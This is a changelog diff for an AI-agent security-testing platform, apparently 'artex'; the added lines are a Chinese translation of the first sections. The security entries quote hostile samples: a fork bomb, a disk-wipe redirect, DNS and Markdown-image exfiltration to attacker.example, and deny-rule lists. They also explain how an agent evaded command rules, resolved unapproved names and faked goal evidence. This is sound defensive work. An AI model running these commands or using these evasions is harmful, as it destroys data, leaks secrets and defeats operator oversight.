@@ -1,879 +1,879 @@
-# Changelog
+# 变更日志
 
-All notable changes to this project are documented in this file. The format is based on [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
+该项目的所有显着更改都记录在该文件中。该格式基于[保留更改日志](https://keepachangelog.com/en/1.1.0/)。
 
-## [Unreleased]
+## [未发布]
 
-### Added
+### 已添加
 
-- **Docker image builds accept a `GOPROXY` build argument.** On networks that cannot reach `proxy.golang.org`, `docker compose build artex artex-runner` failed at `go mod download` with no way to redirect the Go module proxy. `Dockerfile` and `Dockerfile.runner` now take a `GOPROXY` build argument, `docker-compose.yml` plumbs `GOPROXY` from `.env` into the `artex` and `artex-runner` builds, and `.env.example` documents it with an example. Empty or unset keeps Go's default proxy, so installations that do not set it build exactly as before.
+- **Docker 镜像构建接受 `GOPROXY` 构建参数。** 在无法到达 `proxy.golang.org` 的网络上，`docker compose build artex artex-runner` 在 `go mod download` 处失败，无法重定向 Go 模块代理。 `Dockerfile` 和 `Dockerfile.runner` 现在采用 `GOPROXY` 构建参数，`docker-compose.yml` 将 `GOPROXY` 从 `.env` 插入 `artex` 和 `artex-runner` 构建，并且 `.env.example` 用示例记录它。空或未设置会保留 Go 的默认代理，因此未设置它的安装与以前完全相同。
 
-- **Optional world model sidecar (`artex-jepa`).** A new control-plane sidecar holds a small predictive model of a task's HTTP exchanges. The panel sends it secret-free structural descriptions of what its recording proxy captured for a task (no URL, header value, cookie, token, password or body text) and gets scores back. `ARTEX_JEPA_MODE` is `off` by default, so nothing changes; `shadow` compares the predictions with what happened and stores the calibration per task without acting on it; `active` also turns verified surprises into advisory hint nodes, which `prove_goal` refuses as evidence, and can hold a `WebFetch` call back once, which the worker can repeat to send. The model never names a host, widens scope or approves a rule, and a call is fail-open (25 ms deadline, a circuit breaker after the first failure). `ARTEX_JEPA_RECORD=true` keeps the transition archive the trainer reads, in every mode. The model starts untrained. `Dockerfile.jepa` and the `docker-compose.jepa.yml` overlay run it on an internal network only the panel joins, on a bridge isolated like a task's (Docker Engine 28 or later), with no host port and no egress, and a one-off `jepa-train` job with no network; the Helm chart adds it with `jepa.enabled`, behind a NetworkPolicy that admits only the panel. Checkpoints are safetensors files and nothing is ever unpickled, so weights from someone else cannot run code. A published checkpoint can be downloaded by a separate one-off command (`jepa-fetch` in Compose, `jepa.weights` in Helm, as a Job whose own NetworkPolicy opens TCP 443 on public addresses only): HTTPS only, at most 512 MiB, installed only once its SHA-256 matches, while the service itself keeps no egress. Releases publish the image as `ghcr.io/baarai/artex-jepa`, built from a hash-pinned lock with the CPU build of PyTorch, and `ARTEX_JEPA_IMAGE` makes the overlay pull it instead of building it. Status is read from `GET /api/jepa/status` and `GET /api/tasks/{id}/jepa`; migration `0039_jepa_world_model.sql` adds two per-task tables. See [docs/jepa.md](docs/jepa.md).
+- **可选的世界模型 sidecar (`artex-jepa`)。** 新的控制平面 sidecar 包含任务 HTTP 交换的小型预测模型。面板向其发送记录代理为任务捕获的内容的无秘密结构描述（无 URL、标头值、cookie、令牌、密码或正文）并获取分数。默认情况下，`ARTEX_JEPA_MODE` 是 `off`，因此无需任何更改； `shadow` 将预测与发生的情况进行比较，并存储每个任务的校准而不对其进行操作； `active` 还将经过验证的惊喜转化为咨询提示节点，`prove_goal` 拒绝将其作为证据，并且可以保留一次 `WebFetch` 回调，工作人员可以重复发送该回调。该模型从不命名主机、扩大范围或批准规则，并且调用是失败开放的（25 毫秒截止时间，第一次失败后的断路器）。 `ARTEX_JEPA_RECORD=true` 保留培训师在每种模式下读取的转换存档。模型开始时未经训练。 `Dockerfile.jepa` 和 `docker-compose.jepa.yml` 覆盖层在仅面板加入的内部网络上运行，在像任务（Docker Engine 28 或更高版本）一样隔离的网桥上运行，没有主机端口，没有出口，以及没有网络的一次性 `jepa-train` 作业； Helm 图表将其添加为 `jepa.enabled`，位于仅允许面板的 NetworkPolicy 后面。检查点是安全张量文件，并且任何内容都不会被取消，因此来自其他人的权重无法运行代码。已发布的检查点可以通过单独的一次性命令下载（Compose 中的 `jepa-fetch`，Helm 中的 `jepa.weights`，作为其自己的 NetworkPolicy 仅在公共地址上打开 TCP 443 的作业）：仅 HTTPS，最多 512 MiB，仅在其 SHA-256 匹配时安装，而服务本身不保留出口。版本将图像发布为 `ghcr.io/baarai/artex-jepa`，该图像是通过使用 PyTorch 的 CPU 版本的哈希固定锁构建的，并且 `ARTEX_JEPA_IMAGE` 使覆盖层拉取它而不是构建它。状态从`GET /api/jepa/status`和`GET /api/tasks/{id}/jepa`读取；迁移 `0039_jepa_world_model.sql` 添加两个每个任务表。请参阅[docs/jepa.md](docs/jepa.md)。
 
-### Security
+### 安全性
 
-- **The panel and `artex-runner` refuse to start with a runner token that nothing expanded.** The README and the installation video script showed `ARTEX_RUNNER_TOKEN=$(openssl rand -hex 32)` as a line of `.env`. Compose runs no command it finds in that file, so those 23 characters became the token, the same on every installation that copied the line, and that token is all that authenticates the runner's execution API. Both now refuse to start with a token that holds `$(` or `${` (the panel whatever `ARTEX_SANDBOX` says), and they name the variable without printing its value. The documentation runs the command in a shell and pastes what it prints. An installation that copied the line does not start until `ARTEX_RUNNER_TOKEN` is replaced, and `./update.sh` and `./install.sh` now do it: they replace in `.env` a token that Compose would hand over as written (any `$(`, and `${` between single quotes) with a generated one, and say so in one line that prints neither value. A runner deployed apart from that `.env` needs the new token too. By hand, paste the output of `openssl rand -hex 32`.
+- **面板和 `artex-runner` 拒绝以没有任何扩展的运行器令牌启动。** README 和安装视频脚本将 `ARTEX_RUNNER_TOKEN=$(openssl rand -hex 32)` 显示为 `.env` 的一行。 Compose 不会运行它在该文件中找到的任何命令，因此这 23 个字符成为令牌，在复制该行的每个安装上都是相同的，并且该令牌是验证运行程序执行 API 的所有内容。现在，两者都拒绝以包含 `$(` 或 `${` 的标记开始（无论 `ARTEX_SANDBOX` 所说的面板），并且它们命名变量而不打印其值。该文档在 shell 中运行该命令并粘贴它所打印的内容。复制该行的安装只有在替换 `ARTEX_RUNNER_TOKEN` 后才会启动，而 `./update.sh` 和 `./install.sh` 现在会执行此操作：它们在 `.env` 中替换 Compose 将按书面形式移交的标记（单引号之间的任何 `$(` 和 `${`），并在不打印任何值的一行中如此表示。除了 `.env` 之外部署的运行程序也需要新令牌。手动粘贴 `openssl rand -hex 32` 的输出。
 
-### Fixed
+### 固定
 
-- **Seed intents get a 10-minute budget floor, capped at half the worker run timeout and at the task budget (#1497).** `SeedIntentBudget` was 20% of the task or worker run budget and fell back to 180 s when nothing was configured, so the default `run_seconds=1200` capped a seed intent at 240 s and `run_seconds=0` gave it 180 s; on a slow local model one streamed completion can take longer than that, so a normal seed run was killed by its own cap. The cap now stays at 20% of the task or run budget but never drops below `SeedIntentBudgetFloor` (10 min), never exceeds half of the worker's run timeout, so a short run is not all seed, and is clamped to the task budget when one is set. A task deadline still clamps the run at execution time.
+- **种子意图获得 10 分钟的预算下限，上限为工作线程运行超时的一半和任务预算 (#1497)。** `SeedIntentBudget` 是任务或工作线程运行预算的 20%，在未配置任何内容时回落到 180 秒，因此默认 `run_seconds=1200` 将种子意图上限为 240 秒，而 `run_seconds=0` 则为 180 秒；在缓慢的本地模型上，一次流式完成可能需要比这更长的时间，因此正常的种子运行会被其自身的上限杀死。现在，上限保持在任务或运行预算的 20%，但永远不会低于 `SeedIntentBudgetFloor`（10 分钟），永远不会超过工作线程运行超时的一半，因此短期运行并不全是种子，并且在设置时会限制在任务预算内。任务截止时间仍然会限制执行时的运行。
 
-- **A sandbox runner transport timeout stays a runner outage and keeps the `sandbox_unavailable` pause cause (#1497).** A wrapped `context.DeadlineExceeded` from the sandbox runner while the task context is alive is a transport timeout, not the task's deadline: the task pauses with `sandbox_unavailable` and the sandbox log now names it a runner transport timeout instead of a generic runner outage. An expired run deadline returns the context error and does not pause the task.
+- **沙箱运行器传输超时会导致运行器中断，并保留 `sandbox_unavailable` 暂停原因 (#1497)。** 当任务上下文处于活动状态时，沙箱运行器中的包装 `context.DeadlineExceeded` 是传输超时，而不是任务的截止时间：任务以 `sandbox_unavailable` 暂停，沙箱日志现在将其命名为运行器传输超时，而不是通用运行器中断。过期的运行截止时间会返回上下文错误并且不会暂停任务。
 
 ## [0.7.2] - 2026-12-14
 
-### Security
+### 安全性
 
-- **Android application URIs no longer trigger false network target approvals, and configured ADB endpoints use a worker-only platform exemption (#1475).** `content://`, `package:`, custom dot-less deep-link schemes without a port (`myapp://callback`), and non-network `intent://` URIs are skipped by target extraction, while real network hosts (`http`/`https`, standard network schemes, explicit `host:port`, IP literals, and `intent://` carrying `http(s)` or `S.browser_fallback_url`) remain fail-closed. Configured `ARTEX_ADB_ENDPOINTS` (`host:port`, rejecting metadata/link-local/multicast/bare hosts) are exempted strictly in worker command checks alongside the task egress proxy (never for direct panel dials, never written to `task_scope`, and block rules still win first).
+- **Android 应用程序 URI 不再触发错误的网络目标批准，并且配置的 ADB 端点使用仅限工作人员的平台豁免 (#1475)。** `content://`、`package:`、没有端口的自定义无点深度链接方案 (`myapp://callback`) 和非网络 `intent://` URI 会被目标提取跳过，而真实网络主机（`http`/`https`、标准网络方案、显式 `host:port`、IP 文字以及携带 `http(s)` 或 `S.browser_fallback_url` 的 `intent://`）保持故障关闭。配置的 `ARTEX_ADB_ENDPOINTS`（`host:port`，拒绝 metadata/link-local/multicast/bare 主机）在任务出口代理旁边的工作命令检查中被严格豁免（永远不会用于直接面板拨号，永远不会写入 `task_scope`，并且阻止规则仍然首先获胜）。
 
-- **Loading a target-supplied object, or installing from the target, asks the operator** (#767). Four built-in ask rules, priority 70, time out to deny. They match the `command` value of a tool call, so a note that merely contains the words does not match, and they do not read a script file. Unsafe deserialization covers `pickle` (including `import pickle`, `pickle.load` / `loads`, `Unpickler`, `python -m pickle`), `joblib` / `dill` / `cloudpickle` `.load` / `.loads`, `shelve.open`, `dbm.open`, `marshal.loads`, `torch.load`, `yaml.unsafe_load` / `full_load`, `yaml.load` with an `Unsafe` or `Full` loader, `allow_pickle=True` and `read_pickle`. `yaml.load` with no loader or with `SafeLoader` stays allowed. Python startup covers `sitecustomize`, `usercustomize`, `PYTHONPATH=` and `site.addsitedir(`. Install covers `pip install` of a local path, a `git+` URL, or `--index-url` / `--extra-index-url` / `--find-links` / `-i`, `npm ci`, and `npm install --registry`. `-I` (`--ignore-installed`) does not count as `-i`. A command helper covers `credential_process`, `ProxyCommand`, `KUBECONFIG=`, `kubectl --kubeconfig`, and `git config` of an `alias.`. Piping a script into a shell stays the existing ask rule and is not duplicated. A fresh database and one that already ran v1–v6 both gain the rules (`intercept_default_rules_v7`); a row the operator already created under the same name is left in place. Still open: a loader renamed after import (`p.loads`), `yaml.load` whose `Loader` is a name other than `Unsafe` or `Full`, `pip install` of a path that contains no `/`, `.` or `git+`, `npm install` with no `--registry`, and code that lives only in a file the command names.
+- **加载目标提供的对象，或从目标安装，会询问操作员** (#767)。四个内置询问规则，优先级 70，超时拒绝。它们与工具调用的 `command` 值匹配，因此仅包含单词的注释不匹配，并且它们不读取脚本文件。不安全反序列化涵盖`pickle`（包括`import pickle`、`pickle.load` / `loads`、`Unpickler`、`python -m pickle`）、`joblib` / `dill` / `cloudpickle` `.load` / `.loads`、`shelve.open`、`dbm.open`、 `marshal.loads`、`torch.load`、`yaml.unsafe_load` / `full_load`、`yaml.load` 以及 `Unsafe` 或 `Full` 加载程序、`allow_pickle=True` 和 `read_pickle`。允许使用不带加载程序的 `yaml.load` 或使用 `SafeLoader`。 Python启动涵盖`sitecustomize`、`usercustomize`、`PYTHONPATH=`和`site.addsitedir(`。安装涵盖本地路径的 `pip install`、`git+` URL 或 `--index-url` / `--extra-index-url` / `--find-links` / `-i`、`npm ci` 和 `npm install --registry`。 `-I` (`--ignore-installed`) 不算作 `-i`。命令帮助程序涵盖 `alias.` 的 `credential_process`、`ProxyCommand`、`KUBECONFIG=`、`kubectl --kubeconfig` 和 `git config`。将脚本通过管道传输到 shell 中会保留现有的询问规则并且不会重复。一个新的数据库和一个已经运行 v1-v6 的数据库都获得了规则 (`intercept_default_rules_v7`)；操作员已创建的同名行将保留在原处。仍然打开：导入后重命名的加载程序（`p.loads`），`yaml.load`，其`Loader`是`Unsafe`或`Full`以外的名称，`pip install`的路径不包含`/`，`.`或`git+`，`npm install`不包含`--registry`，以及仅存在于命令名称的文件中的代码。
 
-- **In sandbox required mode a custom HTTP tool's approved proxy is dialled only at the address its approval pinned.** With the target gate on and `ARTEX_SANDBOX=required`, the proxy passed the egress scope check and the target gate, but the sandbox dialer then resolved the proxy name again and connected to whatever in-scope address it answered, without comparing it with the pin, so a name that answered another in-scope address between the approval and the connection was dialled. The connection now goes through the gate's pinned dialer as well: the gate decides on the proxy name as it does outside required mode, and under a pin, a grant or a stored exemption the proxy is dialled at the address the sandbox allowed only when that address is one the decision compared. Otherwise the connection fails closed (`TARGET_RESOLVE_FAILED`, or `TARGET_APPROVAL_PENDING` with an approval request when the gate's own lookup sees the new address). A derived exemption does not compare: it dials the address the sandbox allowed. The egress scope check is unchanged and still comes first, and tools without their own proxy are unchanged.
-- **Asset enrichment no longer resolves a domain that nothing approved.** Every domain asset `insert_assets` wrote was queued for a DNS lookup that the enrichment engine ran from the panel with its own resolver, outside the target gate and the task egress scope: the labels of any name no asset block rule matched reached the name server of its domain (`exfil.never-approved.example`), and revoking a pin or a scope did not stop a lookup already queued. The lookup now carries the target scope of the call that wrote the asset and is decided when it runs, not when it is queued, with the rule the target gate applies before it resolves a name: under a gated scope a name is looked up only when an active pin of the scope on any port of it, a stored exemption on any port of it or an operator-approved egress grant covers it and no asset block rule matches it; a lookup without a target scope resolves nothing, as a probe without one dials nothing; and while `ARTEX_SANDBOX=required` a name outside the task's sandbox egress scope is not looked up either. A refused lookup opens no approval request and is only logged. With the gate off the lookup runs as before, and an approved name writes the same records with the same cooldown.
-- **Six built-in deny rules catch more spellings of the same destructive action.** The curl / wget DELETE rule now takes `curl --request=DELETE` as well as `--request DELETE`, and `-X DELETE` at the end of a short option cluster (`curl -sX DELETE`, `-fsSLX DELETE`, `-sXDELETE`), while a lowercase `-x`, the proxy option that the rule used to catch in `curl -x delete-proxy:8080`, no longer matches; "Kill all processes" takes the signal as `-KILL`, `-SIGKILL`, `-s KILL`, `-n 9` or `--signal KILL` (or 9 or SIGKILL in each form) before `-1`, with an optional `--`; "Flush firewall rules" takes options such as `-t nat`, `--table=nat` or `-w 5` before `-F` / `--flush`; the disk overwrite redirect in "Destructive system commands" covers `/dev/nvme`, `/dev/vd`, `/dev/xvd`, `/dev/hd` and `/dev/mmcblk` next to `/dev/sd`, and now matches `cat /dev/zero > /dev/sda` with a space before the device, which it never did because the redirect sat behind a leading `\b`, and the same rule now matches the fork bomb `:(){ :|:& };:`, which sat behind it too; and the Python DELETE rule takes `request("DELETE", ...)` on any receiver (`requests`, `httpx`, a session or client, `http.client`); and the JS/generic method rule takes a double-quoted verb, which reaches it JSON-escaped (`method="DELETE"`, `requests.request(method="DELETE")`, `"method": "DELETE"`). `kill -9 -10`, `pkill`, `iptables -L | grep -F x`, `2>/dev/null` and redirects to devices that are not disks stay allowed. The seed literals are widened for fresh installs, and a v6 seed (`intercept_default_rules_v6`) rewrites the six rows of an existing database in place when they still carry the old seed text, so a rule the operator edited is left alone, a disabled rule stays disabled and a deleted rule is not recreated. Still open: URL-encoded verbs, JSON-escaped or otherwise encoded command text (`\u003e`, base64), non-shell interpreters and scripts written then run, `tee /dev/sdX` and other writers that are not a redirect, `kill -TERM -1`, `killall -KILL`, and `ip6tables`, `iptables-nft` and `iptables-legacy` flushes.
-- **The egress proxy judges a NAT64 address by the IPv4 address it embeds.** A NAT64 gateway connects `64:ff9b::a.b.c.d` to `a.b.c.d`, and the Docker backend gives the proxy no never-list, so a task scope covering `64:ff9b::/96` (for example `::/0`) let the proxy dial the NAT64 form of loopback, the private ranges, CGNAT and the metadata addresses; this needs IPv6 on the egress network and a NAT64 gateway that translates such addresses. No scope now opens an address in `64:ff9b::/96` whose IPv4 address is in the never-list or default-denied (`0.0.0.0/8`, private, loopback, CGNAT, link-local, metadata, multicast, reserved), not even a scope naming the NAT64 address itself or an IPv4 scope opening the IPv4 range, as the Kubernetes backend's never-list already does. Public addresses in the prefix stay reachable when the scope allows them. The panel's URL checks use the same policy. The local-use prefix `64:ff9b:1::/48` and operator-chosen NAT64 prefixes are not covered: the operator's setup decides where the IPv4 bits sit.
-- **On the Docker backend no task scope opens loopback, link-local, the listed metadata addresses, the Docker networks or the host's bridge addresses.** The runner gave the Docker egress proxy no never-list, so a scope covering them (`0.0.0.0/0`, a private range that holds `egress-net` such as `172.16.0.0/12`, or `::/0` with IPv6 on `egress-net`) let the proxy dial `169.254.169.254`, `168.63.129.16`, `100.100.100.200`, its own loopback, the `egress-net` addresses of the other tasks' proxies and the host's bridge gateways. The runner now passes `ARTEX_NEVER_CIDRS`: the list the Kubernetes backend uses, built by the same code, plus the subnets of `egress-net` and of the task network and the gateway of every bridge network, read when the proxy is created. If the networks cannot be read, no proxy runs. At start-up the runner removes the proxies it finds, and each task gets a new one at its next command. Update the `artex-egress-proxy` image together with the runner (`update.sh` does): an older image ignores `ARTEX_NEVER_CIDRS`. The host's other addresses stay reachable when a scope covers them.
-- **The target gate reads the short, octal, decimal and hex forms of an IPv4 address written without a scheme.** `ExtractTargets` turned these forms into a dotted address only inside a URL (`curl http://127.1:8080` gave `127.0.0.1:8080`), so `curl 0177.0.0.1:8080`, `curl 127.1:8080`, `curl 2130706433:8080` and `curl 0x7f000001:8080`, which curl connects to the same way, named no target and reached loopback, private or metadata addresses without a request or a pin. A scheme-less form with a port is now read with the parser the URL path uses, and a four-part form such as `0177.0.0.1` is read with or without a port, as a dotted quad is. A form that is not four parts and has no port (`curl 2130706433`) is still not read, because a plain number or a version reads the same way, and neither is a form in `0.0.0.0/8`, so port mappings (`-p 8080:80`), times and slice bounds stay out. `NormalizeTarget` now trims every trailing dot of a host in one pass (`http://example.com..` gives `example.com:80`, as a second pass does).
-- **Argv deny and ask rules see commands run by trap, alias, xargs -I and a shell rc file.** Against a rule on `rm`, `trap 'rm -rf /tmp/x' EXIT`, `alias x=rm; x -rf /tmp/x`, `echo rm | xargs -I{} {} -rf /tmp/x` and `bash --rcfile <(echo 'rm -rf /tmp/x') -i` answered "no match". The action of `trap ACTION SIGNAL...` is now parsed and walked like a `bash -c` payload (`trap -l`, `trap -p`, `trap - SIG`, an empty action and a single operand run nothing); each `alias NAME=VALUE` is walked as `VALUE` followed by the words written where the alias is used, so `alias x=rm` matches a rule on `rm` and a longer rule is a possible match; an xargs replace string (`-I R`, `-IR`, `-i`, `--replace[=R]`) in the program word is a possible match, and in another word it counts as a word built at run time, so `xargs -I{} sh -c '{}'` asks too; the script of `--rcfile` or `--init-file` given as a process substitution is walked, and any other rc file except `/dev/null` is a possible match. A trap action or alias value that does not parse, a trap option other than `-l`, `-p` and `-P`, and an alias definition built at run time are possible matches. xargs `--replace` takes no separate value, so the word after it is now read as the command. Code run by a program other than a shell (`awk 'BEGIN{system(...)}'`, `python3 -c 'os.system(...)'`) is still not read.
-- **DSN redaction masks a token-only userinfo, fragment secrets and the pgpassword, passwd and auth keys.** `config.Redact`, which masks the database DSN in the startup log and in connection errors, kept a userinfo without a password (`postgres://s3cr3ttoken@host/db`), so a token in the user part was logged, read only the query of a URL and not its fragment (`#access_token=...`), and did not know the `pgpassword`, `passwd` and `auth` keys. A userinfo without a password is now masked whole, since a token cannot be told apart from a user name (a plain `postgres://postgres@host/db` is masked too; a user name beside a password is kept); fragment parameters are masked with the same key list as query parameters; `pgpassword`, `passwd` and `auth` are masked in the keyword form and in the query, in any letter case; and a URL of any scheme, such as `https://ghp_xxx@github.com/x`, gets the same treatment as a `postgres://` DSN. Host, port, database and the other parameters stay readable.
-- **Custom Python tools ignore modules planted in the workspace.** The custom-tool wrapper ran `python3 -c` with the task workspace as the working directory, and `execPython` ran from its work directory, so a file named like a standard module (`json.py`) that the agent wrote there was imported before the real one and ran in the wrapper process. Both paths now pass `-P`, which keeps the working directory and the script directory out of `sys.path`. Python 3.11 or later is required for custom Python tools: the shipped images use 3.11 and 3.12, and an older host interpreter refuses the flag.
-- **A custom HTTP tool's own proxy is gated when the sandbox is required.** With the target gate on and `ARTEX_SANDBOX=required`, the proxy configured on an http tool was checked only against the task's egress scope and skipped the target gate, so the panel connected to a proxy the operator never approved, which could then forward the request on. The proxy must now be in the egress scope and then pass the target gate as a direct hop, as it does outside required mode; a proxy outside the scope is refused without opening an approval request.
-- **The target gate no longer resolves names that nothing approved.** For every tool call of a gated scope, `CheckTargets` resolved each host name the call wrote with the panel's resolver before it looked at exemptions, grants or pins, and applied the per-call cap only afterwards. The lookup leaves the panel past the sandbox egress boundary and reaches the name server of the domain, so an agent could send data in the labels of a name (`curl http://<data>.attacker.example/`) without the command ever running, and a call naming hundreds of hosts cost two lookups and a pin query per host. A name is now resolved only when a stored exemption on the target, an operator-approved egress grant or an active pin on any port of the name covers it. A name that nothing has approved is not resolved: it gets an approval request that shows the name only. When the operator approves it, the platform resolves the name once and runs the IP block rules on every address it resolves to. If even one address is blocked, the approval is refused: nothing is pinned, the request is closed, and the waiting call is refused with `TARGET_DENIED` (the approver sees the request as already decided: HTTP 409, "Already decided in ARTEX" in a chat). A clean name still pins the addresses it resolved to, and later calls and dials compare against that pin as before. The cap of five targets to request per call is applied before any lookup, and the pins of the scope are read once per call. Behaviour change: the first request for a new name lists no addresses; a new name that does not resolve raises an approval request instead of `TARGET_RESOLVE_FAILED`, and approving it is refused (the request stays open) while the name does not resolve.
-- **Connections the platform opens itself stay bound to the pinned addresses behind a proxy.** The target gate treated every pin as name-only while `ProxyAddr()` was set, which is the case whenever traffic capture is on (even with no global proxy) or a global proxy is set, and a pin approved in that state kept `name_only_effective` and stayed name-only after the proxy was removed. The target fingerprint, asset enrichment and an http custom tool without a proxy dial the target themselves through the pinned dialer, without any proxy, so on a name-only cover they dialed the host name and resolved it again: a name that answered the approved address at approval time and an internal address afterwards had the panel fetch the internal address, and store its status, length, title and server header where the agent reads them. Name-only is now decided per check, from the path that check decides: a call whose traffic goes through a proxy still uses its pins by name, but a connection the pinned dialer opens is never name-only and goes only to the addresses it compared, or fails with an approval request. The `name_only_effective` mark stays on new pins and requests as a record of how they were approved and no longer changes any decision. Behaviour change: a fingerprint, enrichment or http tool dial whose target now answers an address outside its pin raises an address approval while capture or a global proxy is on, and a pin approved behind a proxy asks again for a changed address once the proxy is gone. The approval card for proxied traffic now says that connections the platform opens itself stay bound to the listed addresses.
-- **A fact no longer proves a goal with tool output the agent wrote itself.** `record_fact` tied an observed `tool_output` fact to a recorded `tool_result` whenever one of its evidence lines occurred in that result, without asking where the text came from, so a worker could write sentences into a command's input (`cat > f <<'EOF' ... EOF; cat f`, `echo`, `printf`), quote the output, and `prove_goal` marked the goal met and completed the task with no observation behind it. A result now ties the fact only when none of the evidence lines it contains occurs in the input of a tool call of the same task recorded before it: its own call, and earlier calls, so a file written by one call and read back by another is refused too. Inputs are compared after JSON decoding. Otherwise an older result that holds the line and was not echoed is used, or the fact is stored unverified with a note and cannot prove a goal. A quoted line the agent also typed itself (a `grep` pattern quoted alone, a value it gave an earlier `record_fact`) is now refused as well; quoting the full output line still works. One real output line of 12 characters or more was also enough to tie the whole evidence, so free text on the other lines passed with it: now every non-blank evidence line must be in the one tool result recorded as the fact's provenance, compared without its surrounding whitespace, and a line under 12 characters (`ok`, `}`) must equal a whole output line. Evidence with a line that is not in that result, or with more than 20 lines, is stored unverified with a note; the command and any commentary belong in `detail`. `prove_goal` checks the lines again against the tied result, so a fact stored before this change is refused when a line of its evidence, often the command, is not in that result. Workers must therefore quote output lines only, with the command in `detail`: the `record_fact` description, its `evidence` field and the worker prompt now say so. A stored copy of the previous default texts (v0.7.0 and v0.7.1) is replaced once at startup and an operator's edited text is kept; the worker prompt gets the new default as a new version once, as earlier prompt changes did. An edited worker prompt is replaced too, and the previous text remains in the prompt history. Text the shell rewrites before printing it (escape sequences, `base64 -d`, a sentence split across words or variables) is not detected, and the input check does not run again on facts recorded before this change.
-- **Argv deny and ask rules no longer pass a command they cannot read.** An argv deny or ask rule answered "no match", and the call ran without review, when the program word was an ANSI-C string, a glob, a brace expansion or a variable (`$'nmap'`, `/usr/bin/nm?p`, `n{m,}ap`, `"$T"`), when a `sh -c` or `eval` payload was built at run time, when a shell read its script from a here-string, a here-document, a process substitution or a pipe (`bash <<< 'nmap x'`, `echo 'nmap x' | sh`), when payloads nested more than three levels deep, and for shells and program runners the matcher did not know (`ash`, `mksh`, `rbash`, `posh`, `yash`, `csh`, `tcsh`, `su -c`, `runuser`, `script -c`, `unshare`, `setpriv`, `nsenter`, `systemd-run`, `firejail`, `catchsegv`, `pkexec`). ANSI-C strings are now decoded, literal text fed to a shell on stdin (here-string, here-document, `echo`, `printf` or `cat <<EOF` into a pipe or process substitution, `source <(...)`, `/dev/stdin`) is parsed as a nested command line, and the new shells and runners are unwrapped. When a part of the line that may run the program is only known when it runs (such a program word, a payload or a script produced by another command as in `curl ... | bash`, nesting past the limit, a word built at run time where the rule names an argument, a shell option the matcher does not know), the rule now counts as a possible match: an ask rule asks as configured, and a deny rule asks for an approval that times out to deny, because denying outright would also refuse every ordinary `"$TOOL" ...` call with no way to let it through. A possible match keeps its rule's place in the priority order, and a later rule that denies still decides. A program word whose last path component is fixed text (`"$HOME/bin/curl"`, `~/bin/curl`) is matched by that name. Unknown options on a known wrapper were tried both ways recursively, so `nohup` with a few dozen unknown options took seconds per rule; each position is now walked once and a rule's walk is bounded, and reaching a bound counts as a possible match. Script files (`bash script.sh`, `sh < file`) are still not read.
-- **The sandbox images build from a digest-pinned Debian base.** `Dockerfile.runner`, `Dockerfile.worker` and `Dockerfile.egress-proxy` built their runtime stage from the bare `debian:bookworm-slim` tag, so a rebuild used whatever the tag pointed to that day for the runner (which holds the Docker socket), the worker and the egress proxy. They now use `debian:bookworm-slim@sha256:e67eeead...`, the multi-architecture index the panel `Dockerfile` already pins, which Dependabot keeps current, and a test fails when any `FROM` in the repository's Dockerfiles lacks a digest. The GHCR compose file pins `postgres:16-alpine` to the digest `docker-compose.yml` already uses. The API-recon skill's checklist and harvest script ask for `npm ci --ignore-scripts` against the shipped lockfile instead of `npm install`. The Debian package repositories the images install from are still live, not a frozen snapshot.
-- **The image ships Playwright builds with Chromium 159.** The Dockerfile installed `playwright@1.64.1`, whose Chromium 156.0.8078.4 the shared browser runs, and `@playwright/mcp@0.0.83` and `@playwright/cli@0.1.22`, which bundle Chromium 155.0.8059.12. Both are older than 157.0.8103.50, the release that fixes CVE-2026-125350, a renderer use-after-free exploited in the wild. The pins move to `playwright@1.65.1`, `@playwright/mcp@0.0.86` and `@playwright/cli@0.1.25`, which all bundle Chromium 159.0.8154.6 (Playwright revision 1255), and a test refuses a Dockerfile pin older than the first release of each package with a fixed Chromium. The `playwright-cli` skill installs the same `@playwright/cli` version, and its test-generation guide installs `@playwright/test@1.65.1` instead of running `npm init playwright@latest`; a test keeps the Playwright versions named in skills equal to the Dockerfile pins. Known limitation, unchanged: on Linux these browsers still run with `--no-sandbox`. The image has no setuid sandbox helper and Docker's default seccomp profile gives the executor no user namespaces, so a renderer exploit is contained only by the container and the executor uid; the README now states this next to the shared browser.
-- **Pausing or deleting a task in local mode stops only that task's processes.** With the sandbox off and the executor uid drop on, `Engine.Pause` and `Engine.BeginDelete` sent SIGTERM and then SIGKILL to every process running as the executor uid and never looked at the task directory. Every task runs as that uid, so pausing one task (from the UI, the API, the chat bridge or the Auto agent's `pause_task`) also killed the agents of every other running task, the shared browser, and any process of that uid on the host, even one the server never started. The kill switch now selects a process only when the server started it (escaped daemons are reparented to the server, which is a child subreaper) and its subtree belongs to the task: walking down from the server, the first process that names a task decides for everything below it, through the new `ARTEX_EXEC_TASK` variable that the planner and the worker put in the environment of their Bash, or else through a working directory under `tasks/<id>`. A process group is signalled as a whole only when every live member belongs to the task. With the privilege drop off the same scoping replaces the old rule, which killed every descendant in another process group, so it crossed tasks too. Behaviour change: a process that was reparented to the server, left the task directory and cleared `ARTEX_EXEC_TASK` (for example `cd /; env -i setsid daemon`) is no longer killed by Pause; stdio MCP servers, which start outside the task directory, are left to the end of the agent run, which closes them. Sandbox mode is unchanged.
-- **Markdown images no longer load from other origins.** Finding reports, task reports and transcripts render Markdown written by the agent from target content, and an image in it was fetched by the operator's browser as soon as the view opened: `![x](https://attacker.example/?d=...)` sent whatever the URL carried to an outside host, outside the sandbox egress controls. The Markdown renderer now loads only same-origin images under `/api/` and `/uploads/` (relative paths, or absolute URLs on the console's own origin, checked after dot segments are resolved; protocol-relative URLs, backslashes and encoded slashes are refused) and shows any other image as its alt text and URL, linked when it is an `http(s)` URL, so nothing is fetched until the operator clicks. The Content-Security-Policy sent with every response, console included, adds `img-src 'self' data: blob:`, which also covers images outside Markdown. Behaviour change: images embedded from external hosts in reports and notes, and company logos set to an external URL, no longer display.
-- **Transcripts and noa archives are owner-only, and Norma's Grep no longer installs ripgrep.** Norma writes `<data>/transcripts` and the noa compression archives under `<data>/noa` with 0755 directories and 0644 files, so any other uid on the host, the executor that runs the agent's commands included, could read every conversation (prompts, model output, tool results). At startup every directory in these two trees, the top ones included, now keeps at most its owner bits (0700) and every regular file at most owner read and write (0600); a narrower mode is never widened, and a missing top directory is created 0700. As for the key directory, nothing is changed by path: the trees are walked under an `os.Root` at the data directory, each entry is checked without following symlinks and changed through the descriptor that was checked, and a symlink (`transcripts` or `noa` themselves included), a hard-linked file or any other non-regular entry is refused and left as it is. A refusal or a failed mode change fails the start like a key directory that cannot be locked down: the error joins the isolation self-test, and only `ARTEX_ALLOW_UNISOLATED=1` (or 